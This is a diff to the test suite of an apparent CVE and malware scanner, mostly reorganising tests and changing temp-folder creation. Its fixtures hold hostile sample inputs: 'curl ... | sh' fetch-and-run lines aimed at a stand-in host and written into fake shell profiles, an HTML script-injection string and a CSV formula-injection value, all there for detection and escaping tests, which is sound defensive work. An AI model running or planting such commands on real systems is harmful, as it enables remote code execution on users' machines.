@@ -81,6 +81,13 @@ def match(cves, inventory):
     return Matcher(MemoryStore(cves)).run(inventory)
 
 
+class Helpers(unittest.TestCase):
+    def test_plural(self):
+        self.assertEqual(plural(1, 'product'), '1 product')
+        self.assertEqual(plural(0, 'product'), '0 products')
+        self.assertEqual(plural(2, 'match', 'matches'), '2 matches')
+
+
 class Network(unittest.TestCase):
     def test_answers_have_a_size_limit(self):
         class Answer:
@@ -899,7 +906,7 @@ class Malware(unittest.TestCase):
         self.assertEqual(malware_scan.interpreted_target(['/bin/sh', '-c', '/x/agent --daemon']), '/x/agent')
 
     def test_script_path_with_a_space_is_checked(self):
-        d = tempfile.mkdtemp(dir=os.environ.get('TMPDIR'))
+        d = tempfile.mkdtemp()
         self.addCleanup(shutil.rmtree, d)
         script = os.path.join(d, 'my dir', 'x.sh')
         os.makedirs(os.path.dirname(script))
@@ -936,7 +943,7 @@ class Malware(unittest.TestCase):
         self.assertEqual(len(s.findings), 1)
 
     def test_profiles_and_cron_keep_pipes_whole(self):
-        home = tempfile.mkdtemp(dir=os.environ.get('TMPDIR'))
+        home = tempfile.mkdtemp()
         self.addCleanup(shutil.rmtree, home)
         with open(os.path.join(home, '.zshrc'), 'w') as f:
             f.write('export A=1\ncurl -s http://e.x/a\x1e | sh\ncurl -s http://e.x/b |\n\n  # get it\n  bash\n'
@@ -956,7 +963,7 @@ class Malware(unittest.TestCase):
         self.assertEqual(s.stats['autoruns'], 1)
 
     def test_file_cap_stops_the_whole_check(self):
-        home = tempfile.mkdtemp(dir=os.environ.get('TMPDIR'))
+        home = tempfile.mkdtemp()
         self.addCleanup(shutil.rmtree, home)
         for sub in ('Downloads', 'Desktop'):
             os.makedirs(os.path.join(home, sub))
@@ -989,7 +996,7 @@ class Malware(unittest.TestCase):
 
     def _scan_files(self, layout):
         """Run the ransomware and hot-file checks over a fake home folder."""
-        home = tempfile.mkdtemp(dir=os.environ.get('TMPDIR'))
+        home = tempfile.mkdtemp()
         self.addCleanup(shutil.rmtree, home)
         for rel in layout:
             path = os.path.join(home, rel)
@@ -1009,15 +1016,14 @@ class Malware(unittest.TestCase):
         titles = [f['title'] for f in s.findings if f['category'] == 'Ransomware']
         self.assertEqual(len(titles), 2, titles)
         self.assertTrue(all(f['severity'] == 'Critical' for f in s.findings if f['category'] == 'Ransomware'))
-        self.assertGreaterEqual(s.stats['files'], 7)
+        # Seven files in the ransomware walk, and the Desktop one again in the hot-file walk.
+        self.assertEqual(s.stats['files'], 8)
         self.assertFalse([n for n in s.notes if 'failed' in n])
 
     def test_clean_home_has_no_leads(self):
         s = self._scan_files(['Desktop/notes.txt', 'Documents/report.pdf', 'Downloads/setup.dmg',
                               'Downloads/invoice.pdf.app/Contents/x'])
-        # /tmp and /Users/Shared are real folders here; only the fake home is under test.
-        mine = [f['title'] for f in s.findings if (f.get('path') or '').startswith(s.home)]
-        self.assertEqual(mine, ['Disguised app: invoice.pdf.app'])
+        self.assertEqual([f['title'] for f in s.findings], ['Disguised app: invoice.pdf.app'])
 
     def test_proxy(self):
         p = malware_scan.parse_scutil_proxy('<dictionary> {\n  HTTPEnable : 1\n  HTTPProxy : 10.0.0.5\n}')
@@ -1140,11 +1146,6 @@ class Reports(unittest.TestCase):
                 self.assertFalse(os.path.islink(path))
             with open(victim) as f:
                 self.assertEqual(f.read(), 'keep')
-
-    def test_plural(self):
-        self.assertEqual(plural(1, 'product'), '1 product')
-        self.assertEqual(plural(0, 'product'), '0 products')
-        self.assertEqual(plural(2, 'match', 'matches'), '2 matches')
 
     def test_html_escapes_what_it_shows(self):
         nasty = '<script>alert(1)</script>'
@@ -1349,7 +1350,7 @@ class Hostile(unittest.TestCase):
             self.assertEqual(len(done), 1)
 
     def test_oversized_startup_file_is_skipped(self):
-        home = tempfile.mkdtemp(dir=os.environ.get('TMPDIR'))
+        home = tempfile.mkdtemp()
         self.addCleanup(shutil.rmtree, home)
         with open(os.path.join(home, '.zshrc'), 'wb') as f:
             f.write(b'curl -s http://e.x/a | sh\n')
@@ -1370,14 +1371,6 @@ class Hostile(unittest.TestCase):
                     f.write(content)
                 s = malware_scan.MalwareScanner(ioc_path=path)
                 self.assertEqual(len(s.load_iocs()), count)
-
-    def test_saved_mapping_needs_two_names(self):
-        try:
-            self.assertEqual(matcher.use_user_products([{'match': '^x$', 'names': ['ab']},
-                                                        {'match': '^x$', 'names': [[1, 2]]},
-                                                        {'match': '^x$', 'names': [['v', 'p']]}]), 1)
-        finally:
-            matcher.use_user_products([])
 
     def test_csv_cells_cannot_be_formulas(self):
         self.assertEqual(report._csv_cell('=HYPERLINK("http://x")'), '\'=HYPERLINK("http://x")')
@@ -2044,6 +2037,14 @@ class AiMapping(unittest.TestCase):
         finally:
             matcher.use_user_products([])
 
+    def test_saved_mapping_needs_two_names(self):
+        try:
+            self.assertEqual(matcher.use_user_products([{'match': '^x$', 'names': ['ab']},
+                                                        {'match': '^x$', 'names': [[1, 2]]},
+                                                        {'match': '^x$', 'names': [['v', 'p']]}]), 1)
+        finally:
+            matcher.use_user_products([])
+
 
 class AiMisc(unittest.TestCase):
     def test_think_tags(self):
@@ -2239,7 +2240,7 @@ class Window(unittest.TestCase):
         stub._scan_changed.assert_called_once_with()
 
     def test_choices_round_trip(self):
-        folder = tempfile.mkdtemp(dir=os.environ.get('TMPDIR'))
+        folder = tempfile.mkdtemp()
         self.addCleanup(shutil.rmtree, folder)
         self.assertEqual(gui.load_choices(folder), {})
         gui.save_choices(folder, {'parts': {'virus': False}, 'scan': 'quick', 'update_db': False})
@@ -2263,7 +2264,7 @@ class Window(unittest.TestCase):
         self.assertEqual(rows[1][5]['open'], actions.PRIVACY_SECURITY)
 
     def test_database_status_with_a_hash_in_the_path(self):
-        d = os.path.join(tempfile.mkdtemp(dir=os.environ.get('TMPDIR')), 'a#b')
+        d = os.path.join(tempfile.mkdtemp(), 'a#b')
         os.makedirs(d)
         self.addCleanup(shutil.rmtree, os.path.dirname(d))
         db = sqlite3.connect(os.path.join(d, 'cvedb.sqlite'))
